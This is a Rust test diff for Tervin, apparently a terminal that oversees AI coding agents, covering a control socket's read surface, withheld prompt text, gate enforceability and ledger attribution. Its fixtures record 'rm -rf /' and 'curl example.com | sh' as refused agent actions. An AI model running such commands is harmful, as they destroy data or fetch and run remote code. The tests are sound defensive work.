@@ -404,6 +404,61 @@ fn the_control_socket_is_owner_only_in_an_owner_only_directory() {
     assert_eq!(response["ok"], json!(true), "{response}");
 }
 
+/// What the server *says* restricts the socket is what it actually did.
+///
+/// `ControlSocket::access_control` is how anything outside this module learns what stands
+/// between another account and a surface that reads captured output and fills prompts,
+/// and the numbers it returns are constants in `ctl.rs` rather than a `stat`. A constant
+/// is a claim: leave `set_owner_only` behind while changing one, or narrow the socket
+/// without changing the other, and the report stays confidently wrong while the test
+/// above — which stats the file and knows nothing of the trait — stays green.
+///
+/// So this is the pair held together. It is the platform seam's first obligation: a
+/// Windows implementation answering with a security descriptor owes exactly this, that
+/// the descriptor reported is the descriptor applied.
+///
+/// Umask cleared for the reason the test above gives — at 077 the numbers would be the
+/// machine's rather than `CtlServer::start`'s.
+#[test]
+fn the_socket_reports_the_access_control_it_actually_applied() {
+    use tervin_core::platform::control_socket::{AccessControl, Address};
+    use tervin_core::platform::ControlSocket;
+
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+
+    let umask = set_umask(0);
+    let server =
+        ctl::CtlServer::start(ctl::socket_path(), ws.deps()).expect("could not bind ctl.sock");
+    set_umask(umask);
+
+    let Address::UnixSocket(path) = server.address() else {
+        panic!("the control socket names itself with something that is not a path");
+    };
+    assert_eq!(
+        path,
+        ctl::socket_path(),
+        "a client following the reported address would connect somewhere else"
+    );
+
+    let AccessControl::FileMode { directory, socket } = server.access_control() else {
+        panic!("a Unix socket reports access control that is not mode bits");
+    };
+    assert_eq!(
+        socket,
+        mode_of(path),
+        "the socket's reported mode is not the socket's mode"
+    );
+    assert_eq!(
+        directory,
+        mode_of(
+            path.parent()
+                .expect("the control socket has no directory to check")
+        ),
+        "the directory's reported mode is not the directory's mode"
+    );
+}
+
 #[test]
 fn send_text_without_submit_never_carries_a_return_and_a_return_in_the_payload_is_refused() {
     let _lock = one_at_a_time();
@@ -1212,4 +1267,716 @@ fn what_settings_draws_is_the_switch_the_apple_verbs_consult() {
     assert_eq!(refused, ctl::SWITCHED_OFF);
 
     std::fs::remove_dir_all(&socket).expect("could not clear the blocked socket path");
+}
+
+// -------------------------------------------------------------- the read surface
+//
+// Slice 32.3: five verbs that answer and never act. Everything below goes through the
+// same real socket the verbs above use, against Threads, events and ledger rows written
+// into the real SQLite store by the same functions production writes them with —
+// `upsert_thread`, `append_event`, `ledger::record_refusal` — so what comes back over
+// the wire is a row that made the round trip through the database rather than a value a
+// test handed the handler.
+//
+// The claim these are here for is the negative one. A read surface that returns the
+// right fields is worth little beside one that provably does not return the fields the
+// boundary excluded, so every assertion that something *is* served is paired with the
+// assertion that the prompt text and the agent's words are not — and with the one that
+// says a switch, and only a switch, changes that.
+
+/// A Thread of a named runtime, with a title, in the store the socket reads.
+///
+/// The runtime id is a parameter because the surface is runtime-neutral and the way to
+/// show it is to drive two of them through the same verbs and get the same shape back.
+fn record_thread(
+    ws: &Workspace,
+    runtime_id: &str,
+    display_name: &str,
+    title: &str,
+) -> tervin_core::ThreadId {
+    let mut thread = tervin_core::thread::Thread::new(
+        tervin_core::AgentIdentity::new(runtime_id, display_name, tervin_core::Tier::Structured),
+        "/tmp/a-project",
+        title,
+    );
+    thread.state = tervin_core::ThreadState::Planning;
+    thread.git_branch = Some("main".to_string());
+    ws.state
+        .store
+        .upsert_thread(&thread)
+        .expect("could not record the Thread");
+    thread.id
+}
+
+/// Append one event to a Thread's timeline, the way an adapter appends one.
+fn record_event(
+    ws: &Workspace,
+    thread_id: &tervin_core::ThreadId,
+    runtime_id: &str,
+    summary: &str,
+    payload: tervin_core::EventPayload,
+) {
+    let event = tervin_core::TervinEvent::new(
+        tervin_core::AgentIdentity::new(runtime_id, runtime_id, tervin_core::Tier::Structured),
+        summary,
+        payload,
+    )
+    .with_thread(thread_id.clone());
+    ws.state
+        .store
+        .append_event(&event, None)
+        .expect("could not record the event");
+}
+
+/// The rows of `read-thread`'s answer of one kind, in order.
+fn events_of<'a>(response: &'a Value, kind: &str) -> Vec<&'a Value> {
+    response["events"]
+        .as_array()
+        .expect("events is not an array")
+        .iter()
+        .filter(|event| event["kind"] == json!(kind))
+        .collect()
+}
+
+#[test]
+fn the_read_surface_serves_what_a_thread_did_and_withholds_what_was_said_in_it() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+
+    let thread_id = record_thread(&ws, "codex", "Codex", "Make the ledger readable");
+    record_event(
+        &ws,
+        &thread_id,
+        "codex",
+        "You asked for the ledger",
+        tervin_core::EventPayload::UserPrompted {
+            text: "the secret is hunter2".to_string(),
+        },
+    );
+    record_event(
+        &ws,
+        &thread_id,
+        "codex",
+        "Codex proposed a plan",
+        tervin_core::EventPayload::PlanProposed {
+            steps: vec![
+                tervin_core::events::PlanStep {
+                    description: "Read the store".to_string(),
+                    touches: vec!["crates/block-engine/src/store.rs".to_string()],
+                },
+                tervin_core::events::PlanStep {
+                    description: "Serve the rows".to_string(),
+                    touches: Vec::new(),
+                },
+            ],
+            raw_text: Some("# Plan\n\nthe document body".to_string()),
+        },
+    );
+    record_event(
+        &ws,
+        &thread_id,
+        "codex",
+        "You approved the plan",
+        tervin_core::EventPayload::PlanApproved {
+            authority: tervin_core::events::DecisionAuthority::Tervin,
+        },
+    );
+    record_event(
+        &ws,
+        &thread_id,
+        "codex",
+        "Codex replied",
+        tervin_core::EventPayload::AgentMessage {
+            text: "I will start with the store.".to_string(),
+            is_reasoning: false,
+            parent_tool_use_id: None,
+        },
+    );
+    record_event(
+        &ws,
+        &thread_id,
+        "codex",
+        "Tervin refused rm -rf /",
+        tervin_core::EventPayload::PermissionDenied {
+            request_id: None,
+            action: "rm -rf /".to_string(),
+            authority: tervin_core::events::DecisionAuthority::Tervin,
+            reason: Some("Deletes outside the worktree.".to_string()),
+        },
+    );
+
+    let mut client = ws.serve();
+
+    // One: the Thread is listed, by the runtime that is driving it, with the plan it
+    // proposed reported as a plan that exists.
+    let listed = client.call(json!({ "verb": "list-threads" }));
+    assert_eq!(listed["ok"], json!(true), "{listed}");
+    let rows = listed["threads"]
+        .as_array()
+        .expect("threads is not an array");
+    let row = rows
+        .iter()
+        .find(|row| row["id"] == json!(thread_id.as_str()))
+        .unwrap_or_else(|| panic!("the Thread is not in the rows: {listed}"));
+    assert_eq!(row["runtime"]["id"], json!("codex"));
+    assert_eq!(row["state"], json!("planning"));
+    // The label the window shows, so a script and the interface say the same words
+    // about the same Thread rather than agreeing only about the enum.
+    assert_eq!(row["state_label"], json!("Planning"));
+    assert_eq!(row["has_plan"], json!(true));
+    assert_eq!(row["branch"], json!("main"));
+
+    // Two: the timeline. What was refused and by whom is served in full — it is the
+    // question the surface was built for — and the prompt and the reply are reported as
+    // withheld, by name, with the setting that would serve them.
+    let read = client.call(json!({ "verb": "read-thread", "thread_id": thread_id.as_str() }));
+    assert_eq!(read["ok"], json!(true), "{read}");
+    let denied = events_of(&read, "permission.denied");
+    assert_eq!(denied.len(), 1, "{read}");
+    assert_eq!(denied[0]["detail"]["action"], json!("rm -rf /"));
+    assert_eq!(denied[0]["detail"]["authority"], json!("tervin"));
+    assert_eq!(
+        denied[0]["detail"]["reason"],
+        json!("Deletes outside the worktree.")
+    );
+
+    let prompted = events_of(&read, "user.prompted");
+    assert_eq!(prompted.len(), 1, "{read}");
+    assert_eq!(prompted[0]["detail"]["withheld"], json!("prompt_text"));
+    assert_eq!(
+        prompted[0]["detail"]["setting"],
+        json!("disclosure.prompt_text")
+    );
+    let message = events_of(&read, "agent.message");
+    assert_eq!(message[0]["detail"]["withheld"], json!("agent_messages"));
+
+    // And nowhere in the whole answer — not in a summary, not in a link, not in a field
+    // this test forgot to look at. The serialised reply is the thing that crossed the
+    // socket, so scanning it is the claim rather than a proxy for it.
+    let whole = read.to_string();
+    assert!(
+        !whole.contains("hunter2"),
+        "the prompt's text crossed the socket: {whole}"
+    );
+    assert!(
+        !whole.contains("I will start with the store"),
+        "the agent's words crossed the socket: {whole}"
+    );
+    assert!(
+        !whole.contains("the document body"),
+        "the plan document crossed the socket: {whole}"
+    );
+
+    // Three: the plan, as steps and an approval — which is what the boundary names as
+    // readable — and never as the document, which is a file.
+    let plan = client.call(json!({ "verb": "read-plan", "thread_id": thread_id.as_str() }));
+    assert_eq!(plan["ok"], json!(true), "{plan}");
+    let steps = plan["plan"]["steps"]
+        .as_array()
+        .expect("steps is not an array");
+    assert_eq!(steps.len(), 2, "{plan}");
+    assert_eq!(steps[0]["description"], json!("Read the store"));
+    assert_eq!(
+        steps[0]["touches"],
+        json!(["crates/block-engine/src/store.rs"])
+    );
+    assert_eq!(plan["plan"]["approved"]["authority"], json!("tervin"));
+    assert_eq!(plan["plan"]["document"]["withheld"], json!("plan_document"));
+
+    // Four: a Thread that proposed no plan answers with a plan of null rather than a
+    // refusal — the Thread was found and the question was answered, and an error there
+    // would be indistinguishable from a mistyped id.
+    let quiet = record_thread(&ws, "claude-code", "Claude Code", "Nothing planned yet");
+    let none = client.call(json!({ "verb": "read-plan", "thread_id": quiet.as_str() }));
+    assert_eq!(none["ok"], json!(true), "{none}");
+    assert_eq!(none["plan"], Value::Null, "{none}");
+
+    // Five: an id this workspace has no Thread for is the stated refusal, naming the id
+    // back, for the reason `read-block`'s is — an empty answer must not read as an empty
+    // Thread.
+    let missing = client.call(json!({ "verb": "read-thread", "thread_id": "thr_not_here" }));
+    assert_eq!(missing["ok"], json!(false), "{missing}");
+    assert_eq!(
+        missing["error"],
+        json!("No Thread thr_not_here in this workspace.")
+    );
+}
+
+#[test]
+fn a_thread_says_whether_tervin_could_have_stopped_it_and_never_guesses() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+
+    // Three Threads, three states of the evidence, and the point is that they are three
+    // different answers rather than two. A runtime Tervin cannot pre-empt and a runtime
+    // nothing has asked about are not the same fact, and a caller that read them the same
+    // way would report a gate Tervin does not have.
+    let held = record_thread(&ws, "claude-code", "Claude Code", "Held before it ran");
+    let watched = record_thread(&ws, "codex", "Codex", "Watched going past");
+    let untested = record_thread(&ws, "aider", "Aider", "Nothing asked yet");
+
+    for (thread_id, runtime, interceptable) in
+        [(&held, "claude-code", true), (&watched, "codex", false)]
+    {
+        record_event(
+            &ws,
+            thread_id,
+            runtime,
+            "asked to run a command",
+            tervin_core::EventPayload::PermissionRequested {
+                request_id: tervin_core::RequestId::new(),
+                action: "rm -rf build".to_string(),
+                risk: tervin_core::RiskAssessment::benign(),
+                interceptable,
+            },
+        );
+    }
+
+    let mut client = ws.serve();
+
+    let gate = |id: &tervin_core::ThreadId, client: &mut Client| -> Value {
+        client.call(json!({ "verb": "read-thread", "thread_id": id.as_str() }))["gate"].clone()
+    };
+
+    let real = gate(&held, &mut client);
+    assert_eq!(real["enforceable"], json!(true), "{real}");
+    assert_eq!(real["requests_observed"], json!(1), "{real}");
+    assert!(
+        real["note"]
+            .as_str()
+            .is_some_and(|n| n.contains("could have stopped")),
+        "{real}"
+    );
+
+    let seen = gate(&watched, &mut client);
+    assert_eq!(seen["enforceable"], json!(false), "{seen}");
+    // The sentence the whole product turns on, in the words the Ledger uses for it.
+    assert!(
+        seen["note"]
+            .as_str()
+            .is_some_and(|n| n.contains("recorded, not approved")),
+        "{seen}"
+    );
+
+    // And the third answer, which is neither: `null` with a sentence saying the evidence
+    // is absent rather than the gate. A `false` here would claim Tervin had watched
+    // something go past that nothing ever asked about.
+    let nothing = gate(&untested, &mut client);
+    assert_eq!(nothing["enforceable"], Value::Null, "{nothing}");
+    assert_eq!(nothing["requests_observed"], json!(0), "{nothing}");
+    assert!(
+        nothing["note"]
+            .as_str()
+            .is_some_and(|n| n.contains("absence of evidence")),
+        "{nothing}"
+    );
+
+    // Read off the newest request and not off all of them: permission mode changes
+    // mid-Thread, and a Thread that was gated an hour ago and is not now would otherwise
+    // go on reporting a gate it no longer has.
+    record_event(
+        &ws,
+        &held,
+        "claude-code",
+        "asked again, with nothing holding it",
+        tervin_core::EventPayload::PermissionRequested {
+            request_id: tervin_core::RequestId::new(),
+            action: "rm -rf build".to_string(),
+            risk: tervin_core::RiskAssessment::benign(),
+            interceptable: false,
+        },
+    );
+    let now = gate(&held, &mut client);
+    assert_eq!(now["enforceable"], json!(false), "{now}");
+    assert_eq!(now["requests_observed"], json!(2), "{now}");
+}
+
+#[test]
+fn the_prompt_text_arrives_only_after_the_setting_that_serves_it_is_turned_on() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+
+    let thread_id = record_thread(&ws, "claude-code", "Claude Code", "A widened read");
+    record_event(
+        &ws,
+        &thread_id,
+        "claude-code",
+        "You asked something",
+        tervin_core::EventPayload::UserPrompted {
+            text: "the secret is hunter2".to_string(),
+        },
+    );
+
+    let mut client = ws.serve();
+    let key = tervin_app::disclosure::Wider::PromptText
+        .key()
+        .expect("prompt text has no setting to turn");
+
+    // Off is the default and it is the absence of a row, not a row saying off: a fresh
+    // profile has never been asked the question.
+    assert_eq!(
+        ws.state
+            .store
+            .kv_get(key)
+            .expect("could not read the setting"),
+        None,
+        "a fresh profile carries a disclosure setting"
+    );
+    let before = client.call(json!({ "verb": "read-thread", "thread_id": thread_id.as_str() }));
+    assert!(!before.to_string().contains("hunter2"), "{before}");
+
+    // The one thing that changes it. Read per request rather than cached, so the same
+    // connection sees the new answer without reconnecting — which is what makes turning
+    // it back off effective rather than advisory.
+    ws.state
+        .store
+        .kv_set(key, "on")
+        .expect("could not widen the disclosure");
+    let after = client.call(json!({ "verb": "read-thread", "thread_id": thread_id.as_str() }));
+    let prompted = events_of(&after, "user.prompted");
+    assert_eq!(
+        prompted[0]["detail"]["text"],
+        json!("the secret is hunter2"),
+        "{after}"
+    );
+
+    // And off again is off again, on the same connection.
+    ws.state
+        .store
+        .kv_set(key, "off")
+        .expect("could not narrow the disclosure");
+    let again = client.call(json!({ "verb": "read-thread", "thread_id": thread_id.as_str() }));
+    assert!(!again.to_string().contains("hunter2"), "{again}");
+}
+
+#[test]
+fn the_disclosure_table_says_what_is_off_and_what_was_never_built() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+    let mut client = ws.serve();
+
+    let table = client.call(json!({ "verb": "disclosure" }));
+    assert_eq!(table["ok"], json!(true), "{table}");
+    assert!(
+        !table["serves"]
+            .as_array()
+            .expect("serves is not an array")
+            .is_empty(),
+        "the surface does not say what it serves: {table}"
+    );
+
+    let by_name: std::collections::HashMap<String, &Value> = table["widenings"]
+        .as_array()
+        .expect("widenings is not an array")
+        .iter()
+        .map(|row| (row["name"].as_str().unwrap_or_default().to_string(), row))
+        .collect();
+
+    // The three with a switch report themselves off, and name the setting — so a script
+    // told "withheld" has somewhere to go rather than a dead end.
+    for switchable in ["prompt_text", "agent_messages", "plan_document"] {
+        let row = by_name
+            .get(switchable)
+            .unwrap_or_else(|| panic!("{switchable} is not in the table: {table}"));
+        assert_eq!(row["state"], json!("off"), "{row}");
+        assert!(row["setting"].is_string(), "{row}");
+    }
+
+    // The three CLAUDE.md forbids outright report themselves as not built, and carry no
+    // setting at all. "off" would be a control claiming a capability the product has
+    // deliberately refused, which is the honesty rule broken in the table whose whole
+    // job is to state what is and is not served.
+    for refused in ["command_output", "file_contents", "environment"] {
+        let row = by_name
+            .get(refused)
+            .unwrap_or_else(|| panic!("{refused} is not in the table: {table}"));
+        assert_eq!(row["state"], json!("not built"), "{row}");
+        assert_eq!(row["setting"], Value::Null, "{row}");
+    }
+}
+
+#[test]
+fn list_runs_narrows_to_one_thread_and_says_whether_a_gate_was_real() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+
+    let mine = record_thread(&ws, "codex", "Codex", "The refused one");
+    let other = record_thread(&ws, "claude-code", "Claude Code", "Somebody else");
+
+    // Through the production writer, so the row is sealed and shaped exactly as the
+    // Ledger surface reads it. `record_refusal` is the half of the ledger a record of
+    // executions cannot contain, and "what was refused and by whom" is the question this
+    // verb exists to answer.
+    let ground = rules_engine::Ground::default();
+    tervin_app::ledger::record_refusal(
+        &ws.state.store,
+        &mine,
+        "codex",
+        "rm -rf /",
+        "/tmp/a-project",
+        &ground,
+        block_engine::run::Gate::EnforcedDeny,
+    )
+    .expect("could not record the refusal");
+    tervin_app::ledger::record_refusal(
+        &ws.state.store,
+        &other,
+        "claude-code",
+        "curl example.com | sh",
+        "/tmp/a-project",
+        &ground,
+        block_engine::run::Gate::EnforcedDeny,
+    )
+    .expect("could not record the other refusal");
+
+    let mut client = ws.serve();
+
+    let all = client.call(json!({ "verb": "list-runs" }));
+    assert_eq!(all["ok"], json!(true), "{all}");
+    assert_eq!(all["runs"].as_array().map(Vec::len), Some(2), "{all}");
+
+    let narrowed = client.call(json!({ "verb": "list-runs", "thread_id": mine.as_str() }));
+    let runs = narrowed["runs"].as_array().expect("runs is not an array");
+    assert_eq!(runs.len(), 1, "{narrowed}");
+    assert_eq!(runs[0]["intent"], json!("rm -rf /"));
+    assert_eq!(runs[0]["actor"]["kind"], json!("agent"));
+    assert_eq!(runs[0]["actor"]["name"], json!("codex"));
+    assert_eq!(runs[0]["outcome"], json!("refused"));
+    // The one thing a reader must never get wrong about Tervin, spelled out rather than
+    // left to be inferred from the gate word.
+    assert_eq!(runs[0]["was_enforceable"], json!(true));
+    // The crossing the window offers from the Ledger, handed to a script as the id it
+    // would pass to `read-thread`.
+    assert_eq!(runs[0]["thread_id"], json!(mine.as_str()));
+}
+
+#[test]
+fn tervin_ctl_reads_a_thread_a_plan_and_the_ledger_from_the_real_binary() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+
+    let thread_id = record_thread(&ws, "codex", "Codex", "Driven from a script");
+    record_event(
+        &ws,
+        &thread_id,
+        "codex",
+        "Codex proposed a plan",
+        tervin_core::EventPayload::PlanProposed {
+            steps: vec![tervin_core::events::PlanStep {
+                description: "Serve the rows".to_string(),
+                touches: Vec::new(),
+            }],
+            raw_text: None,
+        },
+    );
+    let _client = ws.serve();
+
+    let (code, stdout, stderr) = run_ctl(ws.home(), &["list-threads"]);
+    assert_eq!(code, Some(cli::EXIT_OK), "{stderr}");
+    let listed: Value = serde_json::from_str(stdout.trim()).expect("stdout was not JSON");
+    let ids: Vec<&str> = listed["threads"]
+        .as_array()
+        .expect("threads is not an array")
+        .iter()
+        .filter_map(|row| row["id"].as_str())
+        .collect();
+    assert!(ids.contains(&thread_id.as_str()), "{ids:?}");
+
+    let (code, stdout, stderr) = run_ctl(ws.home(), &["read-plan", thread_id.as_str()]);
+    assert_eq!(code, Some(cli::EXIT_OK), "{stderr}");
+    let plan: Value = serde_json::from_str(stdout.trim()).expect("stdout was not JSON");
+    assert_eq!(
+        plan["plan"]["steps"][0]["description"],
+        json!("Serve the rows")
+    );
+
+    // The table a script reads before it trusts a short answer, over the same binary.
+    let (code, stdout, stderr) = run_ctl(ws.home(), &["disclosure"]);
+    assert_eq!(code, Some(cli::EXIT_OK), "{stderr}");
+    let table: Value = serde_json::from_str(stdout.trim()).expect("stdout was not JSON");
+    assert!(
+        table["widenings"].as_array().is_some_and(|w| w.len() == 6),
+        "{table}"
+    );
+
+    // A refusal leaves stdout empty and the reason on stderr, so a pipe never parses the
+    // apology as data — the same contract `read-block` holds.
+    let (code, stdout, stderr) = run_ctl(ws.home(), &["read-thread", "thr_not_here"]);
+    assert_eq!(code, Some(cli::EXIT_FAILED));
+    assert_eq!(stdout, "");
+    assert!(stderr.contains("No Thread thr_not_here"), "{stderr}");
+
+    // And a flag this verb does not take is refused by name rather than skipped, for the
+    // reason `send-text`'s unknown words are: a dropped filter answers with the whole
+    // ledger under the impression it is one Thread's.
+    let (code, _stdout, stderr) = run_ctl(ws.home(), &["list-runs", "--everything"]);
+    assert_eq!(code, Some(cli::EXIT_USAGE));
+    assert!(stderr.contains("--everything"), "{stderr}");
+}
+
+/// The Block a shell with Tervin's integration reports for `command` in `pane`.
+///
+/// A real [`BlockBuilder`] and a real [`terminal_core::OscScanner`], fed the marker
+/// bytes `assets/tervin.zsh` writes — `133;A` for the prompt, `7373;cmd=` carrying the
+/// command line base64-encoded, `133;C` for the start and `133;D` for the status. The
+/// one thing standing in is the pty that would have carried them: what a real shell puts
+/// on the wire is `blocks_end_to_end.rs`'s claim, made against a real login zsh, and
+/// repeating it here would be that test again rather than this one.
+fn block_for(
+    pane: &PaneId,
+    cwd: &str,
+    command: &str,
+    spill: &std::path::Path,
+) -> block_engine::Block {
+    use base64::Engine as _;
+    let mut builder = BlockBuilder::new(
+        pane.clone(),
+        SessionId::new(),
+        cwd.to_string(),
+        spill.to_path_buf(),
+    );
+    let mut scanner = terminal_core::OscScanner::new();
+    let bytes = format!(
+        "\x1b]133;A\x07$ \x1b]133;B\x07\x1b]7373;cmd={};shell=zsh\x07\x1b]133;C\x07ok\r\n\x1b]133;D;0\x07",
+        base64::engine::general_purpose::STANDARD.encode(command)
+    );
+    let signals = scanner
+        .feed_indexed(bytes.as_bytes())
+        .into_iter()
+        .filter_map(|hit| {
+            terminal_core::signals::parse(&hit.payload).map(|signal| {
+                terminal_core::PositionedSignal {
+                    start: hit.start_offset,
+                    end: hit.end_offset,
+                    signal,
+                }
+            })
+        })
+        .collect();
+    let events = builder.consume(&terminal_core::PtyChunk {
+        pane_id: pane.clone(),
+        bytes: bytes.into_bytes(),
+        signals,
+        pending_marker: scanner.pending_marker(),
+        mode_changes: scanner.mode_changes().to_vec(),
+        queries: Vec::new(),
+        color_scheme_updates: false,
+        alternate_screen: false,
+    });
+    events
+        .into_iter()
+        .find_map(|event| match event {
+            block_engine::BlockEvent::Finished(block) => Some(block),
+            _ => None,
+        })
+        .expect("the markers did not close a block")
+}
+
+#[test]
+fn a_command_the_socket_submitted_is_recorded_in_the_ledger_as_the_tool_and_not_as_the_user() {
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+    let (pane_id, output) = ws.open_shell();
+    let mut client = ws.serve();
+
+    let command = "printf 'ledger %s\\n' external";
+    let response = client.call(json!({
+        "verb": "send-text",
+        "pane_id": pane_id.as_str(),
+        "text": command,
+        "submit": true,
+        "tool": "deploy.sh",
+    }));
+    assert_eq!(response["ok"], json!(true), "{response}");
+    // The command actually ran, which is what makes the row below a record of something
+    // rather than of an intention.
+    wait_for_output(&output, "ledger external");
+
+    let cwd = std::env::temp_dir().display().to_string();
+    let block = block_for(&pane_id, &cwd, command, &ws.state.spill_dir);
+    tervin_app::ledger::record_block(&ws.state.store, &ws.state.origins, &block)
+        .expect("the ledger refused the row")
+        .expect("a finished block wrote no row");
+
+    let row = &ws.state.store.recent_runs(1).expect("could not read")[0].run;
+    assert_eq!(
+        row.actor,
+        block_engine::run::Actor::External {
+            tool: "deploy.sh".to_string()
+        },
+        "a command a script submitted was filed as the person at the keyboard"
+    );
+    assert_eq!(row.intent, command);
+
+    // And the same command typed at that prompt afterwards is the user's. One submit
+    // attributes one Block; there is no second name left to give out.
+    let typed = block_for(&pane_id, &cwd, command, &ws.state.spill_dir);
+    tervin_app::ledger::record_block(&ws.state.store, &ws.state.origins, &typed)
+        .expect("the ledger refused the row");
+    assert_eq!(
+        ws.state.store.recent_runs(1).expect("could not read")[0]
+            .run
+            .actor,
+        block_engine::run::Actor::Human,
+        "a command the user typed took a name the socket had already spent"
+    );
+}
+
+#[test]
+fn a_command_the_socket_submitted_reports_the_gate_that_let_it_through() {
+    // The other half of the row, over the same real socket into the same real shell.
+    // Tervin Rules held this command, allowed it, and wrote both halves of the pair — and
+    // the Run said `ungated`, *no rule asked about this*, beside a command a rule had just
+    // answered. `Store::gate_for` keys on a Thread and this route has none, so the
+    // decision was in the database and unreachable.
+    //
+    // And the same command typed at that prompt afterwards is ungated for real: nobody
+    // asked about theirs. That pair is the whole claim — the fix must reach one row and
+    // not the one beside it.
+    let _lock = one_at_a_time();
+    let ws = Workspace::open();
+    let (pane_id, output) = ws.open_shell();
+    let mut client = ws.serve();
+
+    let command = "printf 'gated %s\\n' external";
+    let response = client.call(json!({
+        "verb": "send-text",
+        "pane_id": pane_id.as_str(),
+        "text": command,
+        "submit": true,
+        "tool": "deploy.sh",
+    }));
+    assert_eq!(response["ok"], json!(true), "{response}");
+    wait_for_output(&output, "gated external");
+
+    let cwd = std::env::temp_dir().display().to_string();
+    tervin_app::ledger::record_block(
+        &ws.state.store,
+        &ws.state.origins,
+        &block_for(&pane_id, &cwd, command, &ws.state.spill_dir),
+    )
+    .expect("the ledger refused the row")
+    .expect("a finished block wrote no row");
+
+    let submitted = &ws.state.store.recent_runs(1).expect("could not read")[0].run;
+    assert_eq!(
+        submitted.gate,
+        block_engine::run::Gate::EnforcedAllow,
+        "a command Tervin Rules held and allowed was recorded as one nothing asked about"
+    );
+    assert!(submitted.gate.was_enforceable());
+
+    tervin_app::ledger::record_block(
+        &ws.state.store,
+        &ws.state.origins,
+        &block_for(&pane_id, &cwd, command, &ws.state.spill_dir),
+    )
+    .expect("the ledger refused the row");
+    assert_eq!(
+        ws.state.store.recent_runs(1).expect("could not read")[0]
+            .run
+            .gate,
+        block_engine::run::Gate::Ungated,
+        "a command the user typed inherited the gate the socket's submit had passed"
+    );
 }
